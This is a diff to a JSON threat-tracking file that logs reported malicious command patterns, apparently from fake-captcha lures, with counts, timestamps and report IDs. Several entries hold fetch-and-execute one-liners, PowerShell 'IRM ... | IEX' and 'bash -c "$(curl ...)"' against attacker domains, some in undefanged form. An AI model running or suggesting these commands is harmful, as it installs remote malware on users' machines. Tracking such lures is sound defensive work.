@@ -148,58 +148,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 195,
-    "FirstSeen": "2026-12-01T20:48:26.783000+00:00",
-    "LastSeen": "2026-12-08T14:59:48.984000+00:00",
+    "ReportCount": 150,
+    "FirstSeen": "2026-12-01T21:04:22.746000+00:00",
+    "LastSeen": "2026-12-08T20:52:24.317000+00:00",
     "ReportIds": [
-      "cmx565t9h028a0omlsbe8o3og",
-      "cmx567dd3029i0omlm1zmlwxd",
-      "cmx567kkt02be0omlxsbqmw2m",
-      "cmx567y5i02ct0omlomrnang1",
-      "cmx5689al02dx0omlamkat210",
-      "cmx568duf02gd0omlqnlnct3m",
-      "cmx5691y002ha0omlp0lu08dr",
-      "cmx5694h302hr0omlyb0evqhx",
-      "cmx569fl302j60omlh575t9s6",
-      "cmx569m7j02k10omlr351car2",
-      "cmx569zpz02ll0omlrw2coflf",
-      "cmx56a00b02ln0omlphgntakl",
-      "cmx56a9d302mw0omlf3wf9e5y",
-      "cmx56aifx02no0omlkxmq9kuq",
-      "cmx56aind02np0omlfkq4mw8e",
-      "cmx56awfc02px0omlln6x3xv0",
-      "cmx56bcg302ra0oml9vsbhhuv",
-      "cmx56bfl202rl0omlnqenlxf6",
-      "cmx56bvaa02tb0oml03bl1pd1",
-      "cmx56bvli02td0omlypegk7wl",
-      "cmx56c95q02xd0omlpblyorh2",
-      "cmx56cf9p03040omlvyifgj5v",
-      "cmx56cgko03070oml4hzczgfg",
-      "cmx56cpme031y0oml83395us2",
-      "cmx56ct87032t0omljhmt597r",
-      "cmx56d50c034d0oml4avlbzu8",
-      "cmx56dfsq03580omln08gvgh1",
-      "cmx56dk8v03630oml3amk4naf",
-      "cmx56doll036t0omluineoqka",
-      "cmx56dsb1037s0omlddy7vl15",
-      "cmx56ehdf039t0oml4mu3yj7e",
-      "cmx56ehn8039u0omlh99igrya",
-      "cmx56ejkr03a50omllfs8e70h",
-      "cmx56en4r03cn0oml3yca9wjw",
-      "cmx56f3ot03dh0omlxxqg58b3",
-      "cmx56fetc03e80omlkezd5rac",
-      "cmx56fwmq03ez0omljthzfw7o",
-      "cmx56g2p403gi0omli8zy4j20",
-      "cmx56gh8403i50oml8r7xh6nn",
-      "cmx56gwlf03ix0omlmgh8yluc",
-      "cmx56hag903jp0omlg2pwo0ng",
-      "cmx56hn3903ll0omlaammyjmm",
-      "cmx56hwqk03mh0omll8za5wh2",
-      "cmx56i6kr03nx0omlbb3pmelz",
-      "cmx56if1n03p40omlv646a8z7",
-      "cmx56j1if03ps0omlzoyzgymq",
-      "cmx56jijq03rq0oml46bvcst6",
-      "cmx56kd0b03u00oml2ml9raqj",
       "cmx56qavs03x60omli7b5xuzq",
       "cmx56qmcn03yt0omln9kie2ki",
       "cmx56r6ye04060omlyvhkzaup",
@@ -346,7 +298,10 @@
       "cmxe6ndtv04ev0omlrutd1cmv",
       "cmxe746it04g90omlsqynl8fw",
       "cmxeqrlac069o0omls1r8x78e",
-      "cmxetsfn206d50oml2zvtvasc"
+      "cmxetsfn206d50oml2zvtvasc",
+      "cmxf6cmro00u90oml15w2l5wl",
+      "cmxf6ds2f00ve0omlfy27ii5s",
+      "cmxf6dv7e00zj0oml4t1fa4v6"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
@@ -531,19 +486,6 @@
     ]
   },
   {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T20:59:10.791000+00:00",
-    "LastSeen": "2026-12-01T20:59:10.791000+00:00",
-    "ReportIds": [
-      "cmx56jm6603s00oml9dyos995"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia[.]ask-the-rehabber[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -554,19 +496,6 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hzimaykk.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T20:58:09.697000+00:00",
-    "LastSeen": "2026-12-01T20:58:09.697000+00:00",
-    "ReportIds": [
-      "cmx56ib3303oo0omlc9fmq57d"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hzimaykk[.]ask-the-rehabber[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
